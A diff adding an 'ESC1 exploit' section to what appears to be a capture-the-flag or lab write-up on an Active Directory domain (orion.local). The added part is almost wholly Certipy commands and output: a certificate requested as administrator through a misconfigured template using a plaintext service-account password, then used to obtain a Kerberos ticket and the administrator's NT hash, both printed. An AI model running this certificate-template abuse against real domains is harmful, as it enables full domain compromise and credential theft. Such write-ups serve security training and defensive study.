@@ -540,7 +540,37 @@ Certificate Templates
 
 ### ESC1   exploit
 
+```
+certipy-ad req -u "svc-pki" -p 'Pki@Orion2026!' -dc-ip 10.0.0.5 -target 'dc01.orion.local' -ca "orion-DC01-CA" -template "OrionAuth" -upn "administrator@orion.local" -sid "S-1-5-21-285037524-3800758587-3641439792-500"
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
+[*] Requesting certificate via RPC
+[*] Request ID is 43
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'administrator@orion.local'
+[*] Certificate object SID is 'S-1-5-21-285037524-3800758587-3641439792-500'
+[*] Saving certificate and private key to 'administrator.pfx'
+[*] Wrote certificate and private key to 'administrator.pfx'
+
+```
+
+```
+certipy-ad auth -pfx administrator.pfx -dc-ip "$IP"
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Certificate identities:
+[*]     SAN UPN: 'administrator@orion.local'
+[*]     SAN URL SID: 'S-1-5-21-285037524-3800758587-3641439792-500'
+[*]     Security Extension SID: 'S-1-5-21-285037524-3800758587-3641439792-500'
+[*] Using principal: 'administrator@orion.local'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'administrator.ccache'
+[*] Wrote credential cache to 'administrator.ccache'
+[*] Trying to retrieve NT hash for 'administrator'
+[*] Got hash for 'administrator@orion.local': aad3b435b51404eeaad3b435b51404ee:54c9fa5ad8849c9414602fe021314d49
+
+```
 ## Flags  
 
 **Try youself**
